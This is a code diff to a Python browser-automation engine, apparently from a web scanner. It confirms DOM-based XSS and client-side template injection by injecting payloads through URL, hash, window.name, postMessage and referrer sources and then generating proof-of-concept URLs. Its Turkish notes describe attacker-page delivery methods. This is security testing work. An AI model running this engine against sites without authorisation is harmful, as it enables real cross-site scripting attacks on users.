+            pls = domtaint.exploit_payloads(h["sink"], h.get("snippet", ""),
+                                            h.get("canary", ""), m)
+            if src[0] == "p":
+                pls = [x.replace("alert(/%s/.source)" % m, "alert('%s')" % m) for x in pls]
+            for payload in pls:
+                if self._fired(self._exploit_nav(page_url, src, payload), m):
+                    phase = self._phase_of(m)
+                    lead["verified"] = True
+                    lead["how"] = "dom-execution"
+                    lead["severity"] = "high"
+                    lead["verified_payload"] = payload
+                    lead["payload"] = payload
+                    lead["verified_via"] = src[0]
+                    lead["confirm_marker"] = m
+                    lead["trigger"] = phase
+                    lead["poc"] = (domtaint.inject_url(page_url, src, payload)
+                                   if src[0] in ("q", "f", "h", "k", "p") else page_url)
+                    notes = []
+                    if phase != "auto":
+                        notes.append("kullanici etkilesimi gerekir (sayfadaki gorunur "
+                                     "bir elemana tiklama)")
+                    if src[0] == "m":
+                        og = _msg_origin(page_url, src[1])
+                        notes.append("postMessage kaynakli: saldirgan sayfanin bu sayfayi "
+                                     "cerceveleyebilmesi ya da window.open ile acabilmesi "
+                                     "gerekir; kabul edilen origin: %s" % og)
+                    elif src[0] == "w":
+                        notes.append("window.name kaynakli: saldirgan sayfa hedefi isimli "
+                                     "pencerede acar")
+                    elif src[0] == "r":
+                        notes.append("document.referrer kaynakli: saldirgan sayfa "
+                                     "<meta name=referrer content=unsafe-url> ile "
+                                     "%s/?<payload> adresinden hedefe yonlendirir"
+                                     % domtaint.ATTACKER)
+                    elif src[0] == "p":
+                        notes.append("yol kaynakli: payload URL yolunun son parcasina eklenir")
+                    if notes:
+                        lead["note"] = "; ".join(notes)
+                    done_sinks.add(h["sink"])
+                    break
+            out.append(lead)
+        self._taint_skipped = skipped
+        if framework:
+            c = self.csti_page(page_url, names)
+            if c is not None:
+                out.append(c)
+        return out
+
+    def csti_page(self, page_url, names=None):
+        plan = domtaint.Plan(page_url, names)
+        values = {}
+
+        def vf(kind, name):
+            c = plan.canary(kind, name)
+            values[c] = (kind, name)
+            return c + "{{7*191}}"
+
+        target = plan.build(vf)
+        page = self._new_page()
+        text = ""
+        try:
+            page.on("dialog", lambda d: _safe_dismiss(d))
+            page.goto(target, wait_until="domcontentloaded")
+            self._settle(page, self.dom_wait)
+            text = page.evaluate("document.body ? document.body.innerText : ''") or ""
+        except Exception:
+            pass
+        finally:
+            try:
+                page.close()
+            except Exception:
+                pass
+        src = None
+        for c, s in values.items():
+            if c + "1337" in text:
+                src = s
+                break
+        if src is None:
+            return None
+        m = new_marker()
+        lead = {"url": page_url, "how": "csti-client", "sources": [_src_label(src)],
+                "sinks": ["template-expression"], "verified": False, "severity": "medium",
+                "evaluated": True}
+        for tpl in domtaint.CSTI_PAYLOADS:
+            payload = tpl % m
+            if self._fired(self._exploit_nav(page_url, src, payload), m):
+                lead.update({"verified": True, "how": "dom-execution", "severity": "high",
+                             "verified_payload": payload, "payload": payload,
+                             "verified_via": src[0], "confirm_marker": m,
+                             "poc": domtaint.inject_url(page_url, src, payload)})
+                break
+        return lead
 
     def confirm_dom(self, d) -> bool:
         kinds = _dom_kinds(d.get("sources", []))
@@ -618,52 +1284,228 @@ class Engine:
         if not kinds or not base:
             d["verified"] = False
             return False
-        js_sink = any(s in _JS_SINKS for s in d.get("sinks", []))
+        sinks = d.get("sinks", [])
+        js_sink = any(s in _JS_SINKS for s in sinks)
+        url_sink = any(any(u in (s or "") for u in _URL_SINKS) for s in sinks)
         m = new_marker()
+        names = d.get("params") or []
         for kind in kinds:
-            for payload in _dom_candidates(js_sink, m):
-                if self._fired(self._dom_inject(base, kind, payload), m):
+            for payload in _dom_candidates(js_sink, m, url_sink):
+                self._last_target = None
+                if self._fired(self._dom_inject(base, kind, payload, names), m):
+                    phase = self._phase_of(m)
                     d["verified"] = True
                     d["how"] = "dom-execution"
                     d["severity"] = "high"
                     d["verified_payload"] = payload
                     d["verified_via"] = kind
                     d["payload"] = payload
-                    d["poc"] = (base + "#" + payload) if kind == "hash" else base
+                    d["trigger"] = phase
                     d["confirm_marker"] = m
+                    if kind == "hash":
+                        d["poc"] = base + "#" + payload
+                    elif kind == "search":
+                        d["poc"] = self._minimize_search(base, payload, names, m) \
+                            or self._last_target or base
+                    else:
+                        d["poc"] = base
+                        d["note"] = "kaynak %s: PoC icin degeri %s uzerinden ver" % (
+                            kind, {"name": "window.name", "message": "postMessage",
+                                   "cookie": "cerez", "storage": "localStorage"}.get(kind, kind))
+                    if phase != "auto":
+                        d["note"] = ((d.get("note") + "; ") if d.get("note") else "") + \
+                            "kullanici etkilesimi gerekir"
                     return True
         d["verified"] = False
         return False
+
+    def _minimize_search(self, base, payload, names, m):
+        parts = urlsplit(base)
+        try:
+            existing = [k for k, _ in parse_qsl(parts.query, keep_blank_values=True)]
+        except Exception:
+            existing = []
+        cands = []
+        for n in list(names or []) + existing + list(domtaint.COMMON_NAMES):
+            if n and n not in cands:
+                cands.append(n)
+        for n in cands[:6]:
+            url = domtaint.inject_url(base, ("q", n), payload)
+            if self._fired(self._run(lambda p, u=url: p.goto(u, wait_until="domcontentloaded"),
+                                     wait=self.dom_wait), m):
+                return url
+        return None
+
+
+_ESC_SUFFIX = "<x'\""
+
+
+def _msg_origin(url, name):
+    if "|" in str(name):
+        return str(name).split("|", 1)[1]
+    return domtaint.msg_origins(url)[0]
+
+
+def _safe_dismiss(d):
+    try:
+        d.dismiss()
+    except Exception:
+        pass
+
+
+def _src_label(src):
+    kind, name = src
+    return {"q": "query:" + str(name), "f": "fragment-route:" + str(name),
+            "h": "location.hash", "k": "location.hash:" + str(name),
+            "w": "window.name", "p": "location.pathname", "r": "document.referrer",
+            "m": "postMessage:" + str(name).split("|")[0]}.get(kind, str(src))
 
 
 VERIFY_METHODS = ("GET", "CSTI-GET", "PATH", "POST", "POST-JSON", "GRAPHQL",
                   "HEADER", "COOKIE", "STORED")
 
 
+_TAINT_COVERED = ("search", "hash", "name", "message", "path", "referrer")
+
+
+def _pick_pages(pages, per_host):
+    out = []
+    count = {}
+    seen = set()
+    for pg in pages or []:
+        u = pg.get("url") if isinstance(pg, dict) else pg
+        if not u:
+            continue
+        parts = urlsplit(u)
+        key = (parts.hostname, parts.path, parts.fragment.split("?")[0])
+        if key in seen:
+            continue
+        seen.add(key)
+        h = parts.hostname or ""
+        if per_host and count.get(h, 0) >= per_host:
+            continue
+        count[h] = count.get(h, 0) + 1
+        out.append(pg if isinstance(pg, dict) else {"url": u, "params": []})
+    return out
+
+
+CONFIRM_FIELDS = ("verified", "verified_payload", "payload", "poc_payload", "confirm_marker",
+                  "trigger", "how", "severity", "note", "screenshot", "verify_skip")
+
+
+def finding_key(f):
+    return "%s %s %s %s" % ((f.get("method") or "GET").upper(), f.get("url", ""),
+                            f.get("param", ""), f.get("context", ""))
+
+
 def run(findings, dom=None, timeout=8.0, headless=True, capture=False,
-        storage_state=None, auth_headers=None) -> dict:
-    dom = dom or []
+        storage_state=None, auth_headers=None, dom_wait=2000, pages=None,
+        taint_per_host=40, dom_brute_cap=30, on_progress=None, user_agent=None,
+        extra_headers=None, rps=0.0, done_confirm=None, on_confirm=None,
+        done_pages=None, on_page=None) -> dict:
+    dom = dom if dom is not None else []
+    done_confirm = done_confirm or {}
+    done_pages = done_pages or {}
     f_targets = [f for f in findings if (f.get("method") or "GET").upper() in VERIFY_METHODS]
-    d_targets = [d for d in dom if _dom_kinds(d.get("sources", []))]
+    taint_pages = _pick_pages(pages, taint_per_host)
+    n_pages = len(_pick_pages(pages, 0))
     summary = {
         "supported": available(),
         "confirmed": 0, "candidates": len(f_targets),
-        "dom_confirmed": 0, "dom_candidates": len(d_targets),
+        "dom_confirmed": 0, "dom_candidates": 0,
+        "taint_pages": len(taint_pages), "taint_hits": 0,
+        "taint_pages_skipped": max(0, n_pages - len(taint_pages)),
+        "taint_hits_skipped": 0, "resumed": 0,
     }
-    if not summary["supported"] or (not f_targets and not d_targets):
+    if not summary["supported"]:
         return summary
-    with Engine(timeout=timeout, headless=headless, capture=capture,
-                storage_state=storage_state, auth_headers=auth_headers) as eng:
-        for f in f_targets:
-            try:
-                if eng.confirm_finding(f):
-                    summary["confirmed"] += 1
-            except Exception:
-                f["verified"] = False
-        for d in d_targets:
-            try:
-                if eng.confirm_dom(d):
-                    summary["dom_confirmed"] += 1
-            except Exception:
-                d["verified"] = False
+    if not f_targets and not taint_pages and not dom:
+        return summary
+    static_new = list(dom)
+    try:
+        with Engine(timeout=timeout, headless=headless, capture=capture,
+                    storage_state=storage_state, auth_headers=auth_headers,
+                    dom_wait=dom_wait, user_agent=user_agent,
+                    extra_headers=extra_headers, rps=rps) as eng:
+            for f in f_targets:
+                k = finding_key(f)
+                if k in done_confirm:
+                    f.update(done_confirm[k])
+                    summary["resumed"] += 1
+                    if f.get("verified"):
+                        summary["confirmed"] += 1
+                    continue
+                try:
+                    if eng.confirm_finding(f):
+                        summary["confirmed"] += 1
+                except KeyboardInterrupt:
+                    raise
+                except Exception:
+                    f["verified"] = False
+                if on_confirm:
+                    on_confirm(k, {x: f[x] for x in CONFIRM_FIELDS if x in f})
+                if on_progress:
+                    on_progress(f)
+            tainted = set()
+            observed = {(urlsplit(pg["url"]).hostname, urlsplit(pg["url"]).path)
+                        for pg in taint_pages}
+            for pg in taint_pages:
+                if pg["url"] in done_pages:
+                    leads = [dict(x) for x in done_pages[pg["url"]]]
+                    summary["resumed"] += 1
+                else:
+                    try:
+                        leads = eng.taint_page(pg["url"], pg.get("params") or [],
+                                               static_path=bool(pg.get("path_src")),
+                                               static_ref=bool(pg.get("ref_src")),
+                                               origin_hints=pg.get("origin_hints") or [])
+                        summary["taint_hits_skipped"] += getattr(eng, "_taint_skipped", 0)
+                    except KeyboardInterrupt:
+                        raise
+                    except Exception:
+                        leads = []
+                    if on_page:
+                        on_page(pg["url"], leads)
+                for ld in leads:
+                    summary["taint_hits"] += 1
+                    if ld.get("verified"):
+                        summary["dom_confirmed"] += 1
+                        lp = urlsplit(ld["url"])
+                        tainted.add((lp.hostname, lp.path))
+                    dom.append(ld)
+                if on_progress:
+                    for ld in leads:
+                        on_progress(ld)
+            brute = []
+            for d in static_new:
+                dp = urlsplit(d.get("url") or "")
+                path = (dp.hostname, dp.path)
+                kinds = _dom_kinds(d.get("sources", []))
+                if path in tainted and all(k in _TAINT_COVERED for k in kinds):
+                    d["superseded"] = True
+                    continue
+                if not kinds:
+                    continue
+                sinks_l = " ".join(d.get("sinks") or []).lower()
+                if path in observed and all(k in _TAINT_COVERED for k in kinds) \
+                        and "eval" not in sinks_l:
+                    d["note"] = ("calisma aninda izlemede kaynak sinke ulasmadi; "
+                                 "statik ipucu olarak kaldi")
+                    continue
+                brute.append(d)
+            brute = brute[:dom_brute_cap] if dom_brute_cap else brute
+            summary["dom_candidates"] = len(brute) + summary["taint_hits"]
+            for d in brute:
+                try:
+                    if eng.confirm_dom(d):
+                        summary["dom_confirmed"] += 1
+                except KeyboardInterrupt:
+                    raise
+                except Exception:
+                    d["verified"] = False
+                if on_progress:
+                    on_progress(d)
+    except KeyboardInterrupt:
+        summary["interrupted"] = True
+    dom[:] = [d for d in dom if not d.get("superseded")]
     return summary
